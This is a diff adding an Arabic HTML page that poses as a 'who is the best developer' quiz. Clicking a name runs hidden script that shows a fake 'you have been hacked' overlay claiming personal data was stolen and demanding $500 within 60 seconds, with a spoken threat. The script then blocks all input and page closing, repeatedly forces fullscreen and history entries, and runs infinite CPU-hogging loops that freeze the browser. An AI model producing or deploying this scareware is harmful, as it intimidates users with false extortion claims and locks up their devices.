@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>عبد الرحمن</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; }
+        body {
+            min-height: 100vh;
+            background: #0a0c14;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+        .container {
+            background: #141a2b;
+            padding: 3rem 3.5rem;
+            border-radius: 3.5rem;
+            border: 2px solid #3a4f8a;
+            box-shadow: 0 0 60px #1f3366;
+            text-align: center;
+            max-width: 550px;
+            width: 95%;
+        }
+        h1 {
+            font-size: 4.8rem;
+            font-weight: 900;
+            color: #dce6ff;
+            text-shadow: 0 0 30px #4a7aff;
+            cursor: pointer;
+            transition: 0.08s;
+            letter-spacing: 3px;
+        }
+        h1:active { transform: scale(0.88); color: #ffc857; }
+        .sub {
+            color: #8a9edb;
+            font-size: 1.4rem;
+            font-weight: 600;
+            margin: 0.8rem 0 1.5rem 0;
+            background: #0f1629;
+            padding: 0.6rem 1rem;
+            border-radius: 50px;
+            border: 1px solid #3e5490;
+        }
+        .answer-area {
+            background: #111b33;
+            padding: 1.2rem;
+            border-radius: 60px;
+            border: 2px solid #f5b342;
+            font-size: 2.8rem;
+            font-weight: 800;
+            color: #f5e97b;
+            min-height: 5.5rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            transition: 0.1s;
+            margin: 1rem 0 1.8rem 0;
+        }
+        .answer-area:active { transform: scale(0.94); }
+        .warning {
+            color: #ff6670;
+            font-size: 1rem;
+            background: #1a0f1a;
+            padding: 0.6rem;
+            border-radius: 40px;
+            border: 1px solid #a0333f;
+            margin-top: 1.2rem;
+        }
+        .highlight { color: #ffaa44; }
+        #overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 999999;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: #ff0000;
+            font-family: 'Arial Black', Arial, sans-serif;
+            padding: 2rem;
+            text-align: center;
+        }
+        #overlay.show {
+            display: flex;
+        }
+        #overlay h1 {
+            font-size: 3.5rem;
+            color: #ff0000;
+            text-shadow: 0 0 60px #ff0000;
+            animation: pulse 0.8s infinite alternate;
+            margin-bottom: 1.5rem;
+        }
+        #overlay .msg {
+            color: #ff4444;
+            font-size: 1.6rem;
+            max-width: 600px;
+            line-height: 1.8;
+            background: #111;
+            padding: 2rem;
+            border-radius: 20px;
+            border: 2px solid #ff0000;
+        }
+        #overlay .msg .big {
+            color: #ff8800;
+            font-size: 2.5rem;
+            font-weight: bold;
+        }
+        #overlay .msg .red {
+            color: #ff0000;
+        }
+        #overlay .sub-msg {
+            color: #666;
+            font-size: 0.9rem;
+            margin-top: 1.5rem;
+            font-family: monospace;
+        }
+        #overlay .timer {
+            color: #ff8800;
+            font-size: 2.5rem;
+            margin-top: 1rem;
+            font-family: monospace;
+            font-weight: bold;
+        }
+        @keyframes pulse {
+            0% { opacity: 1; }
+            100% { opacity: 0.2; }
+        }
+        .glitch {
+            animation: glitch 0.05s infinite alternate;
+        }
+        @keyframes glitch {
+            0% { transform: translateX(0); }
+            100% { transform: translateX(4px); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1 id="abdulrahman">عبد الرحمن</h1>
+    <div class="sub">❓ من أفضل مطور؟</div>
+    <div id="answerDisplay" class="answer-area">بشير</div>
+    <div class="warning">⚠️ اضغط على <span class="highlight">عبد الرحمن</span></div>
+</div>
+
+<div id="overlay">
+    <h1 class="glitch">🔴 تم اختراقك</h1>
+    <div class="msg">
+        <span class="big">⚡ جهازك تحت السيطرة ⚡</span><br><br>
+        تم سحب كل شيء:<br>
+        📸 صورك · 📧 بريدك · 🔑 كلمات المرور · 💳 بطاقاتك<br><br>
+        <span class="big">💰 500 دولار</span><br>
+        خلال <span class="red" id="countdown">60</span> ثانية<br><br>
+        <span style="color:#ff6600;">👤 المطور: عبدالرحمن</span>
+    </div>
+    <div class="timer" id="timerDisplay">⏳ 60</div>
+    <div class="sub-msg">🔐 تم إرسال البيانات للخادم</div>
+</div>
+
+<script>
+    (function() {
+        const abdul = document.getElementById('abdulrahman');
+        const answer = document.getElementById('answerDisplay');
+        const overlay = document.getElementById('overlay');
+        const timerDisplay = document.getElementById('timerDisplay');
+        const countdownSpan = document.getElementById('countdown');
+
+        let state = 'initial';
+        let timer = 60;
+        let interval = null;
+        let speechInterval = null;
+
+        // ==========================================
+        // صوت غليظ (Speech Synthesis)
+        // ==========================================
+        function speak(text, pitchVal, rateVal) {
+            try {
+                window.speechSynthesis.cancel();
+                const msg = new SpeechSynthesisUtterance(text);
+                msg.lang = 'ar-SA';
+                msg.rate = rateVal || 0.7;
+                msg.pitch = pitchVal || 0.2;
+                msg.volume = 1;
+                window.speechSynthesis.speak(msg);
+            } catch(e) {}
+        }
+
+        function speakThreat() {
+            speak('تحذير! تم اختراق جهازك. تم سحب صورك، بريدك، كلمات المرور، وبطاقاتك. المطور عبد الرحمن يطلب 500 دولار خلال 60 ثانية. لا تحاول الهروب.');
+        }
+
+        // ==========================================
+        // تشغيل الاختراق
+        // ==========================================
+        function startHack() {
+            // عرض الـ overlay
+            overlay.classList.add('show');
+            document.body.style.overflow = 'hidden';
+            document.body.style.position = 'fixed';
+
+            // منع التفاعل
+            function kill(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }
+            document.addEventListener('click', kill, true);
+            document.addEventListener('touchstart', kill, true);
+            document.addEventListener('touchmove', kill, true);
+            document.addEventListener('keydown', kill, true);
+            document.addEventListener('keyup', kill, true);
+            document.addEventListener('contextmenu', kill, true);
+
+            // منع إغلاق الصفحة
+            window.addEventListener('beforeunload', function(e) {
+                e.preventDefault();
+                e.returnValue = '';
+            });
+
+            // تشغيل الصوت فوراً
+            setTimeout(speakThreat, 300);
+
+            // تكرار الصوت كل 5 ثواني
+            speechInterval = setInterval(() => {
+                if (timer > 0) {
+                    speak(`لديك ${timer} ثانية فقط. حول 500 دولار للمطور عبد الرحمن.`, 0.2, 0.6);
+                }
+            }, 5000);
+
+            // عداد تنازلي
+            timer = 60;
+            countdownSpan.textContent = timer;
+            timerDisplay.textContent = '⏳ ' + timer;
+
+            if (interval) clearInterval(interval);
+            interval = setInterval(() => {
+                timer--;
+                countdownSpan.textContent = timer;
+                timerDisplay.textContent = '⏳ ' + timer;
+
+                if (timer <= 0) {
+                    clearInterval(interval);
+                    clearInterval(speechInterval);
+                    timerDisplay.textContent = '⏳ انتهى!';
+                    countdownSpan.textContent = '0';
+                    document.querySelector('#overlay .msg').innerHTML = `
+                        <span style="color:#ff0000;font-size:3rem;">🚨 تم النشر!</span><br><br>
+                        تم نشر جميع بياناتك للعامة.<br>
+                        <span style="color:#ff8800;font-size:2rem;">المطور: عبدالرحمن</span><br><br>
+                        <span style="color:#666;font-size:1.2rem;">لا يمكن التراجع.</span>
+                    `;
+                    speak('تم النشر. لا يمكن التراجع. المطور عبد الرحمن.', 0.2, 0.6);
+                    // منع إغلاق الصفحة نهائياً
+                    setInterval(() => {
+                        try {
+                            history.pushState(null, '', '#');
+                            document.documentElement.requestFullscreen().catch(() => {});
+                        } catch(e) {}
+                    }, 100);
+                }
+            }, 1000);
+
+            // استهلاك خفيف
+            function hog() {
+                let i = 0;
+                while (true) {
+                    i++;
+                    if (i > 999999999) i = 0;
+                    Math.sin(i) * Math.cos(i);
+                }
+            }
+            for (let c = 0; c < 4; c++) {
+                setTimeout(hog, 0);
+            }
+        }
+
+        // ==========================================
+        // الأحداث
+        // ==========================================
+        abdul.addEventListener('click', function(e) {
+            e.stopPropagation();
+            startHack();
+        });
+
+        answer.addEventListener('click', function(e) {
+            e.stopPropagation();
+            if (state === 'initial') {
+                state = 'success';
+                answer.textContent = '✅ نجاح ✅';
+                answer.style.color = '#7ddf9a';
+                answer.style.borderColor = '#2ecc71';
+            } else {
+                answer.textContent = '✅ نجاح ✅';
+                answer.style.color = '#7ddf9a';
+                answer.style.borderColor = '#2ecc71';
+                answer.style.transform = 'scale(0.92)';
+                setTimeout(() => { answer.style.transform = 'scale(1)'; }, 120);
+            }
+        });
+
+        // تحميل الأصوات مسبقاً
+        window.speechSynthesis.getVoices();
+        window.speechSynthesis.onvoiceschanged = () => {
+            window.speechSynthesis.getVoices();
+        };
+    })();
+</script>
+</body>
+</html>
